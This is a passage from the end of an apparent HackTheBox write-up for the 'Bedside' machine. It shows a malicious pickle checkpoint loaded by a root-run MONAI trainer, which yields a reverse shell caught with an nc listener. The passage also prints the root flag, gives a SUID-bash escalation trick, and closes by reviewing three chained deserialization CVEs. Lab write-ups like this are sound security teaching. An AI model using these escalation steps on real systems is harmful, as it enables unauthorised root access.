+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">datawrangler@data-wrangler:/app$ python3 /tmp/bp.py</span><br><span class="line">evil.pt: 883 valid.png: 873</span><br><span class="line">datawrangler@data-wrangler:/app$ <span class="built_in">ls</span> -la /datastore/checkpoints /datastore/processed</span><br><span class="line">/datastore/checkpoints:</span><br><span class="line">-rw-r--r-- 1 datawrangler dataops  883 Jul 21 17:05 aaa_evil.pt</span><br><span class="line">/datastore/processed:</span><br><span class="line">-rw-r--r-- 1 datawrangler dataops  873 Jul 21 17:05 valid.png</span><br></pre></td></tr></table></figure></div>
+
+<p>Root-shell listener up on our box:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nc -lvnp 4445</span><br></pre></td></tr></table></figure></div>
+
+<p>Then, from the <strong>developer</strong> host shell, we invoke the one thing sudo lets us run:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">developer@bedside:~$ sudo -n /usr/bin/python3 /opt/trainer/bedside_trainer.py</span><br></pre></td></tr></table></figure></div>
+
+<p>The trainer’s own log narrates the exploit as it executes, precondition 1 is satisfied (it found our image), then it reaches the checkpoint and loads it:</p>
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">INFO | Device: cpu</span><br><span class="line">INFO | Using 1 samples for training.</span><br><span class="line">INFO | Auto-detected input features: 4096</span><br><span class="line">INFO | Found checkpoint /datastore/checkpoints/aaa_evil.pt, loading with CheckpointLoader (callable mode)...</span><br></pre></td></tr></table></figure></div>
+
+<p>That <code>torch.load</code> never returns cleanly, because the unpickling fired our <code>__reduce__</code> and the listener now has root:</p>
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">Connection received on 10.129.52.177 42346</span><br><span class="line">bash: cannot set terminal process group (2571): Inappropriate ioctl for device</span><br><span class="line">root@bedside:/home/developer# id</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line">root@bedside:/home/developer# cat /root/root.txt</span><br><span class="line">67a34db6e6c81a15b81dab57f16e4adf</span><br></pre></td></tr></table></figure></div>
+
+<p>Rooted.</p>
+<p>One quick note on why a reverse shell and not a SUID bash: the classic <code>cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash</code> silently fails here, because <code>/tmp</code> is mounted <code>nosuid</code> (<code>mount | grep /tmp</code> → <code>tmpfs ... nosuid,nodev,...</code>) and the kernel ignores the setuid bit for anything executed off a <code>nosuid</code> filesystem regardless of its mode, so you’d get a <code>rootbash</code> that runs as <em>you</em>. A reverse shell dodges the issue entirely; if you must have a SUID binary, drop it somewhere not mounted <code>nosuid</code>, like developer’s home.</p>
+<h2 id="Reflections"><a href="#Reflections" class="headerlink" title="Reflections"></a>Reflections</h2><p>Bedside is three deserialization bugs wearing a lab coat, and the fun is that they’re all <em>current</em> CVEs strung into one clean container-to-host story, with each step’s discovery flowing logically from the last:</p>
+<ul>
+<li><strong><code>datawrangler</code> (container) — CVE-2025-64512.</strong> The vhost hunt found <code>research.bedside.htb</code>; its response <em>header</em> named <code>pdfminer.six</code>; that library unpickles a CMap cache whose path we control via a Type0 font’s <code>/Encoding</code>. Upload the pickle, upload a PDF pointing at it, wait for the watcher loop.</li>
+<li><strong><code>developer</code> (host) — CVE-2025-59341.</strong> The <code>filtered</code> port 3000 from nmap turned out to be an internal <code>esm.sh</code> image viewer, reachable once we had a container shell. Its path-traversal LFI reads the <em>host</em> filesystem, which handed us developer’s SSH key and the user flag.</li>
+<li><strong><code>root</code> — CVE-2025-58756.</strong> <code>sudo -l</code> exposed a root-runnable MONAI trainer; reading it showed a <code>torch.load()</code> of the newest checkpoint (pickle, <code>weights_only</code> off on torch 2.5), gated behind a “must decode a real image” check. The checkpoint volume belonged to the container user we already owned, so we staged a malicious <code>.pt</code> plus a valid PNG from <code>datawrangler</code> and pulled the trigger from <code>developer</code>.</li>
+</ul>
+<p>The thread through all of it: don’t deserialize untrusted input, and if your framework does it for you, that’s still your problem. pdfminer, esm.sh and MONAI each learned that the hard way in 2025, and Bedside just lines the three lessons up end to end.</p>
+<p>That was it for Bedside, hope you learned something new!</p>
+<p>-0xkujen</p>
+
+        </div>
+
+        
+            <div class="post-copyright-info px-2 sm:px-6 md:px-8">
+                <div class="article-copyright-info-container">
+    <ul>
+        <li><strong>Title:</strong> Hackthebox: Bedside</li>
+        <li><strong>Author:</strong> Foued SAIDI</li>
+        <li><strong>Created at
+                :</strong> 2026-12-02 11:00:00</li>
+        
+            <li>
+                <strong>Updated at
+                    :</strong> 2026-12-19 14:03:36
+            </li>
+        
+        <li>
+            <strong>Link:</strong> https://kujen5.github.io/2026/12/02/Hackthebox-Bedside/
+        </li>
+        <li>
+            <strong>
+                License:
+            </strong>
+            
+
+            
+                This work is licensed under <a class="license" target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0">CC BY-NC-SA 4.0</a>.
+            
+        </li>
+    </ul>
+</div>
+
+            </div>
+        
+
+        
+
+        
+
+        
+            <div class="article-nav my-8 flex justify-between items-center px-2 sm:px-6 md:px-8">
+                
+                
+                    <div class="article-next border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+                        <a class="next"
+                        rel="next"
+                        href="/2026/11/29/Kaspersky-Security-Analyst-Summit-SAS-2026-Bali-Indonesia/"
+                        >
+                            <span class="title flex justify-center items-center">
+                                <span class="post-nav-title-item">Kaspersky Security Analyst Summit (SAS) 2026 - Bali, Indonesia</span>
+                                <span class="post-nav-item">Next posts</span>
+                            </span>
+                            <span class="right arrow-icon flex justify-center items-center">
+                                <i class="fa-solid fa-chevron-right"></i>
+                            </span>
+                        </a>
+                    </div>
+                
+            </div>
+        
+
+
+        
+    </div>
+
+    
+        <div class="toc-content-container">
+            <div class="post-toc-wrap">
+    <div class="post-toc">
+        <div class="toc-title">On this page</div>
+        <div class="page-title">Hackthebox: Bedside</div>
+        <ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#Overview"><span class="nav-text">Overview</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Reconnaissance"><span class="nav-text">Reconnaissance</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#Vhost-Discovery"><span class="nav-text">Vhost Discovery</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Foothold-CVE-2025-64512-pdfminer-six-pickle-RCE"><span class="nav-text">Foothold - CVE-2025-64512 (pdfminer.six pickle RCE)</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Container-Enumeration"><span class="nav-text">Container Enumeration</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Lateral-Movement-CVE-2025-59341-esm-sh-LFI"><span class="nav-text">Lateral Movement - CVE-2025-59341 (esm.sh LFI)</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Privilege-Escalation-CVE-2025-58756-MONAI-torch-load-pickle-RCE"><span class="nav-text">Privilege Escalation - CVE-2025-58756 (MONAI torch.load pickle RCE)</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Reflections"><span class="nav-text">Reflections</span></a></li></ol>
+
+    </div>
+</div>
+        </div>
+    
+</div>
+
+
+
+                
+
+            </div>
+
+            
+
+        </div>
+
+        <div class="main-content-footer">
+            <footer class="footer mt-5 py-5 h-auto text-base text-third-text-color relative border-t-2 border-t-border-color">
+    <div class="info-container py-3 text-center">
+        
+        <div class="text-center">
+            &copy;
+            
+              <span>2023</span>
+              -
+            
+            2026&nbsp;&nbsp;<i class="fa-solid fa-heart fa-beat" style="--fa-animation-duration: 0.5s; color: #f54545"></i>&nbsp;&nbsp;<a href="/">Foued SAIDI</a>
+        </div>
+        
+            <script data-swup-reload-script src="https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
+            <div class="relative text-center lg:absolute lg:right-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-right">
+                
+                    <span id="busuanzi_container_site_uv" class="lg:!block">
+                        <span class="text-sm">VISITOR COUNT</span>
+                        <span id="busuanzi_value_site_uv"></span>
+                    </span>
+                
+                
+                    <span id="busuanzi_container_site_pv" class="lg:!block">
+                        <span class="text-sm">TOTAL PAGE VIEWS</span>
+                        <span id="busuanzi_value_site_pv"></span>
+                    </span>
+                
+            </div>
+        
+        <div class="relative text-center lg:absolute lg:left-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-left">
+            <span class="lg:block text-sm">POWERED BY <?xml version="1.0" encoding="utf-8"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg class="relative top-[2px] inline-block align-baseline" version="1.1" id="圖層_1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" x="0px" y="0px" width="1rem" height="1rem" viewBox="0 0 512 512" enable-background="new 0 0 512 512" xml:space="preserve"><path fill="#0E83CD" d="M256.4,25.8l-200,115.5L56,371.5l199.6,114.7l200-115.5l0.4-230.2L256.4,25.8z M349,354.6l-18.4,10.7l-18.6-11V275H200v79.6l-18.4,10.7l-18.6-11v-197l18.5-10.6l18.5,10.8V237h112v-79.6l18.5-10.6l18.5,10.8V354.6z"/></svg><a target="_blank" class="text-base" href="https://hexo.io">Hexo</a></span>
+            <span class="text-sm lg:block">THEME&nbsp;<a class="text-base" target="_blank" href="https://github.com/EvanNotFound/hexo-theme-redefine">Redefine v2.5.2</a></span>
+        </div>
+        
+        
+            <div>
+                Blog up for <span class="odometer" id="runtime_days" ></span> days <span class="odometer" id="runtime_hours"></span> hrs <span class="odometer" id="runtime_minutes"></span> Min <span class="odometer" id="runtime_seconds"></span> Sec
+            </div>
+        
+        
+            <script data-swup-reload-script>
+                try {
+                    function odometer_init() {
+                    const elements = document.querySelectorAll('.odometer');
+                    elements.forEach(el => {
+                        new Odometer({
+                            el,
+                            format: '( ddd).dd',
+                            duration: 200
+                        });
+                    });
+                    }
+                    odometer_init();
+                } catch (error) {}
+            </script>
+        
+        
+        
+    </div>  
+</footer>
+        </div>
+    </div>
+
+    
+        <div class="post-tools">
+            <div class="post-tools-container">
+    <ul class="article-tools-list">
+        <!-- TOC aside toggle -->
+        
+            <li class="right-bottom-tools page-aside-toggle">
+                <i class="fa-regular fa-outdent"></i>
+            </li>
+        
+
+        <!-- go comment -->
+        
+    </ul>
+</div>
+
+        </div>
+    
+
+    <div class="right-side-tools-container">
+        <div class="side-tools-container">
+    <ul class="hidden-tools-list">
+        <li class="right-bottom-tools tool-font-adjust-plus flex justify-center items-center">
+            <i class="fa-regular fa-magnifying-glass-plus"></i>
+        </li>
+
+        <li class="right-bottom-tools tool-font-adjust-minus flex justify-center items-center">
+            <i class="fa-regular fa-magnifying-glass-minus"></i>
+        </li>
+
+        <li class="right-bottom-tools tool-dark-light-toggle flex justify-center items-center">
+            <i class="fa-regular fa-moon"></i>
+        </li>
+
+        <!-- rss -->
+        
+
+        
+
+        <li class="right-bottom-tools tool-scroll-to-bottom flex justify-center items-center">
+            <i class="fa-regular fa-arrow-down"></i>
+        </li>
+    </ul>
+
+    <ul class="visible-tools-list">
+        <li class="right-bottom-tools toggle-tools-list flex justify-center items-center">
+            <i class="fa-regular fa-cog fa-spin"></i>
+        </li>
+        
+            <li class="right-bottom-tools tool-scroll-to-top flex justify-center items-center">
+                <i class="arrow-up fas fa-arrow-up"></i>
+                <span class="percent"></span>
+            </li>
+        
+        
+    </ul>
+</div>
+
+    </div>
+
+    <div class="image-viewer-container">
+    <img src="">
+</div>
+
+
+    
+
+</main>
+
+
+    
+<script src="/js/libs/Swup.min.js"></script>
+
+<script src="/js/libs/SwupSlideTheme.min.js"></script>
+
+<script src="/js/libs/SwupScriptsPlugin.min.js"></script>
+
+<script src="/js/libs/SwupProgressPlugin.min.js"></script>
+
+<script src="/js/libs/SwupScrollPlugin.min.js"></script>
+
+<script src="/js/libs/SwupPreloadPlugin.min.js"></script>
+
+<script>
+    const swup = new Swup({
+        plugins: [
+            new SwupScriptsPlugin({
+                optin: true,
+            }),
+            new SwupProgressPlugin(),
+            new SwupScrollPlugin({
+                offset: 80,
+            }),
+            new SwupSlideTheme({
+                mainElement: ".main-content-body",
+            }),
+            new SwupPreloadPlugin(),
+        ],
+        containers: ["#swup"],
+    });
+</script>
+
+
+
+
+
+
+
+<script src="/js/tools/imageViewer.js" type="module"></script>
+
+<script src="/js/utils.js" type="module"></script>
+
+<script src="/js/main.js" type="module"></script>
+
+<script src="/js/layouts/navbarShrink.js" type="module"></script>
+
+<script src="/js/tools/scrollTopBottom.js" type="module"></script>
+
+<script src="/js/tools/lightDarkSwitch.js" type="module"></script>
+
+<script src="/js/layouts/categoryList.js" type="module"></script>
+
+
+
+
+
+    
+<script src="/js/tools/codeBlock.js" type="module"></script>
+
+
+
+
+    
+<script src="/js/layouts/lazyload.js" type="module"></script>
+
+
+
+
+    
+<script src="/js/tools/runtime.js"></script>
+
+    
+<script src="/js/libs/odometer.min.js"></script>
+
+    
+<link rel="stylesheet" href="/assets/odometer-theme-minimal.css">
+
+
+
+
+  
+<script src="/js/libs/Typed.min.js"></script>
+
+  
+<script src="/js/plugins/typed.js" type="module"></script>
+
+
+
+
+
+
+
+<div class="post-scripts" data-swup-reload-script>
+    
+        
+<script src="/js/libs/anime.min.js"></script>
+
+        
+<script src="/js/tools/tocToggle.js" type="module"></script>
+
+<script src="/js/layouts/toc.js" type="module"></script>
+
+<script src="/js/plugins/tabs.js" type="module"></script>
+
+    
+</div>
+
+
+</body>
+</html>
